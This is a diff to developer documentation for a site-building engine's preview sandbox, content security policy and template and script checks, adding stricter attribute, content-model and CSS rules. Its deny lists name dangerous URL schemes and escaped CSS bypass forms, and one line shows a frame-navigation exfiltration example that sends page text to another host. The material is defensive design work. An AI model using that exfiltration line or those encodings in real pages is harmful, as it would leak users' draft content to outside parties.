@@ -670,7 +670,7 @@ import {
   **`renderPreviewDocument(bundle, pageId, options): { html, csp, sandbox }`** is `renderPreview` plus what the host must apply to the frame that shows it.
   **The frame is `<iframe sandbox="<sandbox>" srcdoc="...">` (or a blob URL), where `sandbox` is the returned value, and NEVER has `allow-same-origin`;
   never load the preview from a same-origin `src`.** `sandbox` is `'allow-scripts'` when the page carries a script of the theme or of a plugin and `''` (everything
-  sandboxed) when it carries none. Why: a script of a theme is allowed by design; in a frame on the Console's origin it could read the Console's storage
+  sandboxed) when it carries none; **it never holds `allow-top-navigation`, `allow-popups`, `allow-forms`, `allow-modals` or `allow-same-origin`** (a host that writes its own value must leave them out too: `allow-scripts` alone). Why: a script of a theme is allowed by design; in a frame on the Console's origin it could read the Console's storage
   (`localStorage`, the session token) and call its API as the administrator. A `<meta http-equiv="Content-Security-Policy">` cannot sandbox (browsers ignore the
   `sandbox` directive there), so the attribute is the only way, and `csp` does not repeat it. `csp` is the policy (as a response header, or in the `<meta>` of a
   `srcdoc`, which cannot carry `frame-ancestors`): `default-src 'none'`; `script-src` the **exact addresses** the `assets` resolver gave for scripts (`'self'` for a
@@ -680,6 +680,12 @@ import {
   keeps `img-src 'self' data: https:` for the site's own pictures. `previewCsp(origins, { scripts?, scriptSources? })` builds the same string (the default is the
   strict one). Every page of a preview and of a build of a site with a theme or plugins is also scanned once by `checkBuiltScripts` and each own block's output is
   read again (see "Defence in depth" below); a failure throws.
+  **What a preview shows to the theme's code, and the limit that stays.** The preview document holds the page as drawn (the editor's draft text, the media addresses, the fields of the sample rows
+  that a block shows; no other field of a row, no comment, no token, no setting the page does not draw) and the engine never puts a token or a credential in it; do not add one in the frame's URL or in `data`. A script that runs in
+  the frame can still read everything the frame shows and **navigate the frame itself** (`location = 'https://other/?' + document.body.innerText`): `sandbox` without `allow-top-navigation` keeps it from moving the Console, and
+  `connect-src 'none'`, `form-action 'none'`, `base-uri 'none'` and the image/media policy close every other way out, but CSP has no reliable directive for a navigation of the frame itself (`navigate-to` is not supported by browsers).
+  So treat the draft and the sample rows as visible to the theme's code. For a theme you have not reviewed, preview **without its scripts**: give an `assets` resolver that returns `null` for `ref.kind === 'script'`
+  (the document then links no script and `sandbox` is `''`), or serve previews from an origin of their own that holds nothing.
 - `baseTheme`: the built-in theme `base` (`ThemeManifest`: the tokens of `defaultTheme`, the eight presets as schemes). No files; a
   package cannot use the id `base`.
 
@@ -730,6 +736,15 @@ writing every variant and hiding them with CSS.
   A `>` needs no rule. A run may not end inside a character reference, nor have a value tag directly after `&...` (`entity_split`: write `&amp;`). No value tag may stand
   where it would supply or complete an element or attribute name (`template_tag_in_markup`).
 
+- **Content model (round 3).** The HTML parser, not tag balance, decides what a browser builds, so: `{{children}}` stands only directly inside `div section article li td figure main aside header footer nav fieldset details blockquote`
+  (`children_in_restricted_element`; also from an `{{#if}}` branch, where the parent is the element around the block); `{{md f}}` not directly inside `p h1-h6 ul ol menu dl table thead tbody tfoot tr colgroup select optgroup datalist option button summary caption`
+  (`markdown_in_restricted_element`); the outermost elements of a template may not be `li dt dd tr td th thead tbody tfoot colgroup col caption option optgroup rt rp` (`root_needs_parent`: the block's wrapper is a `div`, where a parser drops or moves them). At build time the output of every own block is
+  also read with the parser's tree rules (implied end tags, `li`/`dd`/`dt`/`option` closing the open one through a `div`, `p` closed by blocks, nested `a`/`button`/`form`/headings, table foster parenting and implied `tbody`, select content, mis-nested formatting elements, foreign content of `<svg>`); anything the parser would change is `block_output_unsafe`.
+- **Attributes are an allow-list** (`unknown_attribute`): the global ones (`class id title lang dir role tabindex hidden translate inert itemscope itemprop itemtype itemid itemref`, `aria-*`, `data-*`) and the usual ones of each element (see `ELEMENT_ATTRIBUTES` in `src/block-template.ts`; an element that is not listed has the global ones only).
+  `referrerpolicy` is `no-referrer`, `same-origin`, `strict-origin` or `strict-origin-when-cross-origin`, and `crossorigin` is empty or `anonymous`, written out (`unsafe_attribute_value`). A raw `<` in an attribute value is `less_than_in_attribute` (write `&lt;`; a `data:` svg image is written percent-encoded, `%3Csvg ...`).
+  `id` and `name`: a fixed value may not be a name that scripts read from `document` or `window` (`RESERVED_DOM_NAMES`, e.g. `getElementById`, `cookie`, `location`, `name`, `top`, `dataLayer`) nor start with `qs-`, `qd-` or `__` (`reserved_dom_name`); a value built from a field starts with a fixed prefix of letters and digits ending in `-` or `_`, `id="item-{{x}}"` (`dom_name_needs_prefix`).
+  The engine writes no script of its own, so its list is the names theme and pack scripts, the editor and the Console read.
+
 **Refused elements and attributes** (denylist): script, style, iframe, object, embed, form, base, meta, link, html/head/body, math, svg, SVG animation, `on*`, `style`,
 `srcdoc`, `form`, `formaction`, `formtarget`, `formmethod`, `formenctype`, `ping`; `data-block-id` and `data-qs-*` are reserved; comments and `<!`/`<?` are refused (they
 could forge the engine's region markers); a helper tag may not make an element or attribute name; `target` is `_blank` (the engine adds
@@ -755,6 +770,7 @@ unbalanced or mis-nested elements and `<div/>`; `{{children}}` twice; `http(s)`/
 outside `<img src>`; a `target` other than `_blank`/`_self`; `ping`, `form`, `formtarget`, `formmethod`, `formenctype`; `<` in `<title>`/`<textarea>`; nesting deeper than 64.
 Since the re-review: a bare `<` (`bare_less_than`), a run that ends inside a character reference (`entity_split`), a `srcset` whose decoded value holds an address of another
 site, `#{{anchorRef}}` (`anchor_ref_prefix`).
+Since round 3 (2026-12-31): `children_in_restricted_element`, `markdown_in_restricted_element`, `root_needs_parent`, `unknown_attribute`, `unsafe_attribute_value`, `less_than_in_attribute`, `reserved_dom_name`, `dom_name_needs_prefix`; a stylesheet that ends in a selector followed by `;` or in `};` (`css_unfinished`).
 
 **Defence in depth.** Even if a template check had a hole, the engine reads what it wrote: (1) the output of every own block, `<div ...>...</div>`, is re-read with the tokenizer of
 `checkBuiltScripts` (`checkBlockMarkup`): one balanced element with the wrapper the engine wrote, closed once at the very end, no comment but the engine's `<!--qs:...-->` markers,
@@ -769,8 +785,7 @@ from tokens, so what the checker sees is what the browser sees. Refused: `@impor
 `behavior`, `-moz-binding`, `image-set()`, `src()`, `image()`, `cross-fade()`, `<` outside strings, unterminated strings and comments.
 Escapes are decoded first (`@\69mport`, `u\72l(`). Each stylesheet must be balanced **by itself** (`( [ {` and their closers; `css_unbalanced`), so a stylesheet cannot
 swallow what the engine writes after it. The written CSS never contains `<`: every character of a name that is not `[A-Za-z0-9_-]` or non-ASCII is a hex
-escape with a closing space (`.md\3a flex`, `\3c `), and the engine writes `<` in the inline preview CSS as `\3c `. A stylesheet must end with `}` or `;` (comments and white space
-after it do not count): one that ends inside an at-rule prelude (`@media print`) would swallow the first rule of the next stylesheet in the preview (`css_unfinished`). Limits: 512 KB per file.
+escape with a closing space (`.md\3a flex`, `\3c `), and the engine writes `<` in the inline preview CSS as `\3c `. A stylesheet must end **between rules**: after a rule's `}` or after an at-rule statement's `;` (`@layer a;`; comments and white space after it do not count). One that ends inside a selector, an at-rule prelude (`@media print`) or after a lone `;` (also `a{b:c};`, since a `;` at the top level belongs to the next prelude) would swallow the first rule of the next stylesheet in the preview (`css_unfinished`). Limits: 512 KB per file.
 
 ### Package limits
 
@@ -805,10 +820,10 @@ left-to-right pass over the characters**, the same in every language; the specif
 browser reads it (name, attributes with quoted or unquoted values, `/`), and anything it cannot read is `markup_not_allowed`; **nothing is skipped** (comments, raw text,
 CDATA and svg content are scanned like text, so no state of a browser can hide a tag from the pass). Refused: every `<script` that is not exactly
 `<script src="<allowed address>" defer></script>` (`src` once, `defer` once without a value, nothing else, `</script>` right after) and any `</script`; any attribute
-starting with `on` and `srcdoc`; `base`, `frame`, `frameset`, `object`, `embed`, `applet`, `portal`, `fencedframe`, `noscript`, `xmp` and the SVG animation elements;
+starting with `on`, `srcdoc`, `attributionsrc`, `ping` and `imagesrcset`, a `referrerpolicy` that is not `no-referrer`, `same-origin`, `strict-origin` or `strict-origin-when-cross-origin`, a `crossorigin` with a value other than empty or `anonymous`; `base`, `frame`, `frameset`, `object`, `embed`, `applet`, `portal`, `fencedframe`, `noscript`, `xmp` and the SVG animation elements;
 `<iframe>` unless its `src` is the YouTube (no-cookie) or Vimeo embed the `video` block writes; `<meta http-equiv>`; `<link>` whose `rel` has `import` or `modulepreload`, or `preload`
 with `as=script`; `javascript:`, `vbscript:` and `data:` (a `data:image/` address is allowed only in the `src` and `srcset` of `img` and `source`) in `href src srcset action formaction poster data cite background longdesc ping manifest codebase usemap icon
-dynsrc lowsrc xlink:href` after decoding character references and removing every character up to U+0020 and U+007F. The result does not depend on the order of the
+dynsrc lowsrc xlink:href attributionsrc imagesrcset profile archive classid` after decoding character references and removing every character up to U+0020 and U+007F. The result does not depend on the order of the
 allowed addresses. An allowed address is `<basePath>/assets/theme.<16-64 hex>.js` or `<basePath>/assets/pack.<id>.<16-64 hex>.js` (else `invalid_script_address`).
 Codes: `script_not_allowed`, `markup_not_allowed`, `invalid_script_address`.
 
